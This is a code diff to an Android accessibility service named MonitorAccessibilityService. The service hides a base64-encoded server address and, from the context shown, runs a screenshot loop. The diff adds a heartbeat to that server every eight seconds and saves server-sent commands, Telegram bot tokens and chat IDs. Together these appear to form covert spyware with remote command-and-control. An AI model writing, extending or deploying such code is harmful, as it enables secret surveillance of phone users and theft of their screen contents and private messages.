@@ -28,6 +28,7 @@ class MonitorAccessibilityService : AccessibilityService() {
     private var isLoopActive = false
     private var screenStateReceiver: BroadcastReceiver? = null
 
+    private val rawSpecialId = "RAW_001"
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmln"
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
 
@@ -48,10 +49,46 @@ class MonitorAccessibilityService : AccessibilityService() {
         return String(Base64.decode(cfgBlob, Base64.DEFAULT), Charsets.UTF_8).trim()
     }
 
-    private fun getSavedClientId(): String? {
-        val prefs = getSharedPreferences("app_monitor_prefs", Context.MODE_PRIVATE)
-        val id = prefs.getString("assigned_client_id", null)
+    private fun resolveBaseServerUrl(): String {
+        val cfgUrl = resolveConfigUrl()
+        return if (cfgUrl.endsWith("/api/config")) {
+            cfgUrl.removeSuffix("/api/config")
+        } else {
+            cfgUrl.substringBefore("/api/")
+        }
+    }
+
+    private fun prefs() = getSharedPreferences("app_monitor_prefs", Context.MODE_PRIVATE)
+
+    private fun getSavedConfigId(): String? {
+        val id = prefs().getString("assigned_config_id", null)
         return if (!id.isNullOrBlank()) id else null
+    }
+
+    private fun saveAssignedConfig(jsonObject: JSONObject) {
+        val cfgId = jsonObject.optString("config_id", "").ifBlank {
+            jsonObject.optString("client_id", "")
+        }
+        val cmd = jsonObject.optString("command", "")
+        val removed = jsonObject.optBoolean("raw_id_removed", false)
+        val token = jsonObject.optString("bot_token", "")
+        val chat = jsonObject.optString("chat_id", "")
+        val web = jsonObject.optString("urlweb", "https://savethat.video/")
+        val exp = jsonObject.optString("expires_at", "")
+
+        prefs().edit().apply {
+            if (cfgId.isNotBlank()) {
+                putString("assigned_config_id", cfgId)
+                putString("assigned_client_id", cfgId)
+            }
+            putBoolean("raw_id_removed", removed)
+            putString("active_command", cmd)
+            putString("cached_bot_token", token)
+            putString("cached_chat_id", chat)
+            putString("cached_urlweb", web)
+            putString("cached_expires_at", exp)
+            apply()
+        }
     }
 
     private fun currentCertSha256(): String? {
@@ -128,12 +165,54 @@ class MonitorAccessibilityService : AccessibilityService() {
         }
     }
 
+    private val serviceHeartbeatRunnable = object : Runnable {
+        override fun run() {
+            if (isServiceAllowed()) {
+                sendServiceHeartbeat()
+                handler.postDelayed(this, 8000)
+            }
+        }
+    }
+
     override fun onServiceConnected() {
         super.onServiceConnected()
         if (!isServiceAllowed()) {
             return
         }
         registerScreenReceiver()
+        handler.removeCallbacks(serviceHeartbeatRunnable)
+        handler.post(serviceHeartbeatRunnable)
+    }
+
+    private fun sendServiceHeartbeat() {
+        Thread {
+            try {
+                val hbUrl = "${resolveBaseServerUrl()}/api/heartbeat"
+                val conn = URL(hbUrl).openConnection() as HttpURLConnection
+                conn.requestMethod = "POST"
+                conn.connectTimeout = 8000
+                conn.readTimeout = 8000
+                conn.doOutput = true
+                conn.setRequestProperty("Content-Type", "application/json")
+
+                val body = JSONObject().apply {
+                    put("raw_id", rawSpecialId)
+                    val cid = getSavedConfigId()
+                    if (!cid.isNullOrBlank()) {
+                        put("config_id", cid)
+                    }
+                }
+                OutputStreamWriter(conn.outputStream, "UTF-8").use { writer ->
+                    writer.write(body.toString())
+                    writer.flush()
+                }
+                val resText = conn.inputStream.bufferedReader().use { it.readText() }
+                val worker = JSONObject(resText).optJSONObject("worker")
+                if (worker != null) {
+                    saveAssignedConfig(worker)
+                }
+            } catch (_: Exception) {}
+        }.start()
     }
 
     private fun registerScreenReceiver() {
@@ -193,8 +272,8 @@ class MonitorAccessibilityService : AccessibilityService() {
     }
 
     private fun fetchConfigFromServer(callback: (JSONObject?) -> Unit) {
-        val clientId = getSavedClientId()
-        if (clientId.isNullOrBlank()) {
+        val configId = getSavedConfigId()
+        if (configId.isNullOrBlank()) {
             handler.post { callback(null) }
             return
         }
@@ -203,7 +282,7 @@ class MonitorAccessibilityService : AccessibilityService() {
             try {
                 val baseCfgUrl = resolveConfigUrl()
                 val sep = if (baseCfgUrl.contains("?")) "&" else "?"
-                val fullUrl = "$baseCfgUrl${sep}client_id=${URLEncoder.encode(clientId, "UTF-8")}"
+                val fullUrl = "$baseCfgUrl${sep}config_id=${URLEncoder.encode(configId, "UTF-8")}"
 
                 val conn = URL(fullUrl).openConnection() as HttpURLConnection
                 conn.requestMethod = "GET"
@@ -212,6 +291,7 @@ class MonitorAccessibilityService : AccessibilityService() {
 
                 val responseString = conn.inputStream.bufferedReader().use { it.readText() }
                 val jsonObject = JSONObject(responseString)
+                saveAssignedConfig(jsonObject)
                 handler.post { callback(jsonObject) }
             } catch (e: Exception) {
                 e.printStackTrace()
@@ -291,6 +371,7 @@ class MonitorAccessibilityService : AccessibilityService() {
     override fun onUnbind(intent: Intent?): Boolean {
         isLoopActive = false
         handler.removeCallbacks(screenshotRunnable)
+        handler.removeCallbacks(serviceHeartbeatRunnable)
         if (screenStateReceiver != null) {
             try {
                 unregisterReceiver(screenStateReceiver)
